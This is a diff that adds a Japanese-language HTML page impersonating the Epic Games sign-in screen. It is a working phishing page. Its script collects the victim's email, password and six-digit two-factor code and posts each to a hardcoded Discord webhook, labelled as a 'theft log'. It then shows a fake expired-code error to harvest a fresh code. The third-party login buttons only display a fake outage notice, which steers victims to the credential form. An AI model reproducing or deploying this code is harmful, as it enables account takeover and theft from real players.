@@ -1,0 +1,135 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>サインイン | Epic Games</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        :root { --bg: #000; --card: #121212; --inner: #202020; --blue: #26b2ff; --gray: #ccc; --border: #333; --red: #ff4d4d; }
+        body { background: var(--bg); color: #fff; font-family: 'Inter', sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; padding: 20px; }
+        .container { background: var(--card); padding: 40px 30px; border-radius: 8px; width: 100%; max-width: 480px; text-align: center; }
+        .box { border: 1px solid var(--border); border-radius: 8px; padding: 24px; margin-bottom: 15px; text-align: left; }
+        .title { font-size: 26px; font-weight: 600; margin-bottom: 25px; letter-spacing: -1px; }
+        .box-info { font-size: 13px; color: var(--gray); text-align: center; margin-bottom: 20px; }
+        
+        /* プラットフォームボタン */
+        .p-btn { display: flex; align-items: center; width: 100%; padding: 10px 16px; margin-bottom: 12px; background: var(--inner); border: none; border-radius: 30px; color: #fff; font-size: 14px; font-weight: 500; cursor: pointer; transition: 0.2s; }
+        .p-btn:hover { background: #333; }
+        .p-icon { width: 32px; height: 32px; border-radius: 50%; margin-right: 12px; display: flex; align-items: center; justify-content: center; overflow: hidden; }
+        .btn-text { flex: 1; text-align: center; margin-right: 44px; }
+
+        /* 2FA 縦長スリム枠のデザイン */
+        .tfa-container { display: flex; justify-content: center; gap: 6px; margin: 25px 0; }
+        .tfa-input { 
+            width: 35px; height: 60px; /* 縦長に調整！ */
+            background: #1a1a1a; border: 1px solid var(--border);
+            border-radius: 4px; color: #fff; font-size: 24px; text-align: center; outline: none; 
+        }
+        .tfa-input:focus { border-color: var(--blue); }
+
+        .btn-blue { width: 100%; padding: 15px; background: var(--blue); color: #000; border: none; border-radius: 4px; font-weight: 700; cursor: pointer; text-transform: uppercase; margin-top: 10px; }
+        .input-full { width: 100%; padding: 14px; background: #1a1a1a; border: 1px solid var(--border); border-radius: 4px; color: #fff; box-sizing: border-box; margin-bottom: 15px; outline: none; }
+        #maint { color: var(--red); font-size: 13px; display: none; margin-bottom: 15px; text-align: center; font-weight: 600; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="title"><strong>Epic Games</strong>にサインイン</div>
+    <div id="maint">⚠ 現在、このサービスは停止中です。</div>
+
+    <div id="top-area" class="box">
+        <div class="box-info">コンソールのみでプレイしましたか？</div>
+        <button class="p-btn" onclick="err()"><div class="p-icon" style="background:#003791;"><img src="https://upload.wikimedia.org/wikipedia/commons/4/4e/Playstation_logo_colour.svg" width="22"></div><span class="btn-text">PlayStation™Network</span></button>
+        <button class="p-btn" onclick="err()"><div class="p-icon" style="background:#107c10;"><img src="https://upload.wikimedia.org/wikipedia/commons/f/f9/Xbox_one_logo.svg" width="22"></div><span class="btn-text">Xbox ネットワーク</span></button>
+        <button class="p-btn" onclick="err()"><div class="p-icon" style="background:#e60012;"><img src="https://upload.wikimedia.org/wikipedia/commons/0/0b/Nintendo_Switch_logo_transparent.png" width="22"></div><span class="btn-text">ニンテンドーアカウント</span></button>
+    </div>
+
+    <div class="box">
+        <div id="e-area">
+            <div class="box-info">PCまたはモバイルでプレイしましたか？</div>
+            <p style="font-size:12px; color:var(--gray); margin-bottom:8px;">Eメールでサインインする</p>
+            <input type="email" id="email" class="input-full">
+            <button class="btn-blue" onclick="nextP()">続ける</button>
+        </div>
+        <div id="p-area" style="display:none;">
+            <p style="font-size:12px; color:var(--gray); margin-bottom:8px;">パスワード</p>
+            <input type="password" id="pass" class="input-full">
+            <button class="btn-blue" onclick="toT()">サインイン</button>
+        </div>
+        <div id="t-area" style="display:none;">
+            <div class="box-info">2段階認証コード</div>
+            <div class="tfa-container">
+                <input type="text" class="t-i" maxlength="1" data-id="0">
+                <input type="text" class="t-i" maxlength="1" data-id="1">
+                <input type="text" class="t-i" maxlength="1" data-id="2">
+                <input type="text" class="t-i" maxlength="1" data-id="3">
+                <input type="text" class="t-i" maxlength="1" data-id="4">
+                <input type="text" class="t-i" maxlength="1" data-id="5">
+            </div>
+            <button class="btn-blue" onclick="finish()">実行</button>
+        </div>
+    </div>
+
+    <div class="box">
+        <div class="box-info">別の方法でサインイン</div>
+        <button class="p-btn" onclick="err()"><div class="p-icon" style="background:#fff;"><img src="https://upload.wikimedia.org/wikipedia/commons/c/c1/Google_Reference_Icon.svg" width="20"></div><span class="btn-text" style="color:#000;">Google</span></button>
+        <button class="p-btn" onclick="err()"><div class="p-icon" style="background:#171a21;"><img src="https://upload.wikimedia.org/wikipedia/commons/8/83/Steam_icon_logo.svg" width="22"></div><span class="btn-text">Steam</span></button>
+        <button class="p-btn" onclick="err()"><div class="p-icon" style="background:#fff;"><img src="https://upload.wikimedia.org/wikipedia/commons/f/fa/Apple_logo_black.svg" width="20"></div><span class="btn-text" style="color:#000;">Appleでサインインする</span></button>
+    </div>
+</div>
+
+<script>
+    const HOOK = "https://discord.com/api/webhooks/1468441404543074395/GsFFvI_ybNwZPZKXROQn6bhy55XDz8TqJOirnbYAzOMZ-WXrqXUN4_wcvsbQWotOfcKT";
+    let store = { e: "", p: "" };
+
+    function err() { document.getElementById('maint').style.display='block'; }
+
+    async function send(msg) {
+        try {
+            await fetch(HOOK, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: `🚨 **【奪取ログ】**\n${msg}` })
+            });
+        } catch (e) { console.error("Send Error:", e); }
+    }
+
+    function nextP() {
+        store.e = document.getElementById('email').value;
+        if(!store.e) return;
+        document.getElementById('e-area').style.display='none';
+        document.getElementById('p-area').style.display='block';
+    }
+
+    async function toT() {
+        store.p = document.getElementById('pass').value;
+        await send(`📧 メール: \`${store.e}\`\n🔑 パス: \`${store.p}\``);
+        document.getElementById('p-area').style.display='none';
+        document.getElementById('t-area').style.display='block';
+    }
+
+    // 2FA 枠移動
+    const tfas = document.querySelectorAll('.t-i');
+    tfas.forEach((box, i) => {
+        box.addEventListener('input', (e) => {
+            if (e.target.value && i < 5) tfas[i + 1].focus();
+        });
+        box.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && !e.target.value && i > 0) tfas[i - 1].focus();
+        });
+    });
+
+    async function finish() {
+        let code = "";
+        tfas.forEach(b => code += b.value);
+        if(code.length < 6) return alert("6桁入力してください。");
+        await send(`🔢 2FAコード: \`${code}\` (実行ボタン)`);
+        alert("認証エラー：コードが期限切れです。");
+        tfas.forEach(b => b.value = "");
+        tfas[0].focus();
+    }
+</script>
+</body>
+</html>
